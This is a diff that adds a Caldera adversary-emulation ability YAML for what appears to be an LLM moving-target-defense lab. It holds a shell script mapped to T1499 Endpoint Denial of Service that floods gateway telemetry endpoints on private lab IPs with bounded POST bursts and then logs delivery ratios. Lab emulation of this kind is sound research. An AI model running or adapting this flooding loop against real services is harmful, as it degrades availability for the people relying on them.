@@ -1,0 +1,52 @@
+- id: 62e7655e-dc3e-49e2-9564-220d7c15582e
+  name: LLM MTD controlled edge HTTP telemetry load
+  description: Sends bounded telemetry traffic to edge gateway endpoints to create measurable lab effects. Volume is high enough to be metered and reports its own delivery ratio.
+  tactic: impact
+  technique:
+    attack_id: T1499
+    name: Endpoint Denial of Service
+  platforms:
+    linux:
+      sh:
+        command: |
+          SCENARIO_ID="${SCENARIO_ID:-sen4_edge2_clouddb}";
+          ATTACK_SENSOR_ID="#{env.attack_sensor_id}";
+          case "${ATTACK_SENSOR_ID}" in "") ATTACK_SENSOR_ID="${SENSOR_ID:-sen4}";; esac;
+          ENTRY_NODE="${ENTRY_NODE:-${ATTACK_SENSOR_ID}}";
+          LOGGER_URL="${LOGGER_URL:-http://10.0.10.14:8000/attack/event}";
+          E_RUN="#{env.evidence_run_id}"; E_TRIAL="#{env.evidence_trial_id}"; E_EPISODE="#{env.evidence_episode_id}"; E_CONDITION="#{env.evidence_condition_id}"; E_STAGE="#{env.evidence_stage_id}"; E_CORR="#{env.evidence_correlation_id}"; E_OP="#{env.evidence_operation_id}"; E_CAP="#{env.evidence_capability_id}"; E_TARGET="#{env.evidence_target_id}"; E_PHASE="#{env.evidence_observation_phase}";
+          REQUESTS="#{env.attack_requests}";
+          case "${REQUESTS}" in ""|*[!0-9]*) REQUESTS="${ATTACK_REQUESTS:-2000}";; esac;
+          SLEEP_SECONDS="#{env.attack_sleep_seconds}";
+          case "${SLEEP_SECONDS}" in ""|*[!0-9.]*) SLEEP_SECONDS="${ATTACK_SLEEP_SECONDS:-0.005}";; esac;
+          PAYLOAD_BYTES="#{env.attack_payload_bytes}";
+          case "${PAYLOAD_BYTES}" in ""|*[!0-9]*) PAYLOAD_BYTES="${ATTACK_PAYLOAD_BYTES:-0}";; esac;
+          MAX_SECONDS="#{env.attack_max_seconds}";
+          case "${MAX_SECONDS}" in ""|*[!0-9]*) MAX_SECONDS="${ATTACK_MAX_SECONDS:-20}";; esac;
+          TARGET_GATEWAYS_FACT="#{env.target_gateways}";
+          case "${TARGET_GATEWAYS_FACT}" in "") TARGET_GATEWAYS_FACT="${TARGET_GATEWAYS:-}";; esac;
+          if [ -n "${TARGET_GATEWAYS_FACT}" ]; then GATEWAYS="${TARGET_GATEWAYS_FACT}"; elif [ "${ATTACK_SENSOR_ID}" = "sen6" ]; then GATEWAYS="http://10.0.2.1:8000/telemetry http://10.0.3.1:8000/telemetry"; else GATEWAYS="http://10.0.2.1:8000/telemetry"; fi;
+          pad="";
+          if [ "${PAYLOAD_BYTES}" -gt 0 ] 2>/dev/null; then pad="$(head -c "${PAYLOAD_BYTES}" /dev/zero 2>/dev/null | tr '\0' 'x')"; fi;
+          echo "[edge_http_abuse] scenario=${SCENARIO_ID} sensor=${ATTACK_SENSOR_ID} gateways=${GATEWAYS} requests=${REQUESTS} sleep=${SLEEP_SECONDS}";
+          accepted=0;
+          failed=0;
+          bytes_sent=0;
+          i=1;
+          start_epoch="$(date +%s 2>/dev/null || echo 0)";
+          while [ "${i}" -le "${REQUESTS}" ]; do now_epoch="$(date +%s 2>/dev/null || echo 0)"; if [ "$((now_epoch - start_epoch))" -ge "${MAX_SECONDS}" ]; then break; fi; for gateway_url in ${GATEWAYS}; do payload="{\"sensor_id\":\"${ATTACK_SENSOR_ID}\",\"sequence\":${i},\"payload_type\":\"caldera_lab_telemetry\",\"value\":99.9,\"caldera_scenario_id\":\"${SCENARIO_ID}\",\"pad\":\"${pad}\"}"; bytes_sent=$((bytes_sent + ${#payload})); status="$(curl -sS -m 1 -o "/tmp/caldera_edge_http_abuse.out" -w "%{http_code}" -X POST "${gateway_url}" -H 'Content-Type: application/json' -d "${payload}")"; case "${status}" in 2*) accepted=$((accepted + 1)) ;; *) failed=$((failed + 1)) ;; esac; done; i=$((i + 1)); sleep "${SLEEP_SECONDS}"; done;
+          end_epoch="$(date +%s 2>/dev/null || echo 0)";
+          duration=$((end_epoch - start_epoch));
+          if [ "${duration}" -lt 1 ]; then duration=1; fi;
+          total=$((accepted + failed));
+          if [ "${total}" -gt 0 ]; then delivery="$(awk "BEGIN{printf \"%.4f\", ${accepted}/${total}}" 2>/dev/null || echo 0)"; else delivery=0; fi;
+          success=false;
+          if [ "${accepted}" -gt 0 ]; then success=true; fi;
+          gateway_seen="${success}";
+          echo "[edge_http_abuse] accepted=${accepted} failed=${failed} delivery_ratio=${delivery} bytes=${bytes_sent} duration=${duration}s";
+          E_NOW="$(date -u +%Y-%m-%dT%H:%M:%SZ)"; E_EVENT="${E_CORR}-${E_PHASE}-edge-result";
+          echo "LLM_MTD_CAPABILITY_RESULT={\"schema_version\":\"llm-mtd-capability-result-v1\",\"occurred_at\":\"${E_NOW}\",\"capability_succeeded\":${success},\"gateway_seen\":${gateway_seen},\"accepted_requests\":${accepted},\"failed_requests\":${failed},\"attacker_delivery_ratio\":${delivery},\"attack_bytes_sent\":${bytes_sent},\"attack_duration_seconds\":${duration}}";
+          curl -sS -m 2 -X POST "${LOGGER_URL}" -H 'Content-Type: application/json' -d "{\"schema_version\":\"llm-mtd-event-v3\",\"event_type\":\"attack_result\",\"event_id\":\"${E_EVENT}\",\"run_id\":\"${E_RUN}\",\"trial_id\":\"${E_TRIAL}\",\"episode_id\":\"${E_EPISODE}\",\"condition_id\":\"${E_CONDITION}\",\"stage_id\":\"${E_STAGE}\",\"correlation_id\":\"${E_CORR}\",\"operation_id\":\"${E_OP}\",\"capability_id\":\"${E_CAP}\",\"target_id\":\"${E_TARGET}\",\"observation_phase\":\"${E_PHASE}\",\"occurred_at\":\"${E_NOW}\",\"observed_at\":\"${E_NOW}\",\"provenance\":{\"source\":\"edge_http_abuse_probe\",\"trust\":\"attacker_observation\",\"authenticated\":false,\"identifier_authority\":\"eval.run_stage\"},\"payload\":{\"evidence_role\":\"capability_observation\",\"attempt_observed\":true,\"outcome_observed\":true,\"capability_succeeded\":${success},\"accepted_requests\":${accepted},\"failed_requests\":${failed},\"attacker_delivery_ratio\":${delivery},\"attack_bytes_sent\":${bytes_sent},\"attack_duration_seconds\":${duration}}}" >/dev/null || true;
+          exit 0;
+        cleanup: |
+          rm -f /tmp/caldera_edge_http_abuse*.out
